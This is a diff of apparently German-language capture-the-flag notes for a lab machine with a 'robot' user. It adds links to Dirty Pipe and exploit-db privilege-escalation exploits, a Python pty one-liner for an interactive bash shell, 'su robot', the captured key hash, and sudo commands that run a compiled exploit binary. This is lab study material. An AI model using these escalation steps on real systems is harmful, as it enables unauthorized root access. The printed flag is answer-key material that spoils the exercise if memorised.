@@ -174,6 +174,9 @@ dirty pipe exploit?
 https://dirtypipe.cm4all.com/
 https://haxx.in/files/dirtypipez.c
 
+
+https://www.exploit-db.com/exploits/37292
+
 ```
 printf "%s\n" $'
 /*
@@ -332,6 +335,14 @@ main(int argc, char **argv)
 
 gcc dp.c -o dc
 
+ytt sehll bekommen
+`python3 -c 'import pty; pty.spawn("/bin/bash");'`
+
+`su robot`
+
+in /home/robot/key-2-of-3.txt
+>der 2te key jetzt mit zugriff\
+>key: 822c73956184f694993bede3eb39f959
 
 echo -e "abcdefghijklmnopqrstuvwxyz" | sudo -S -u robot -n dc   
 echo abcdefghijklmnopqrstuvwxyz | sudo -S -u robot -n dc
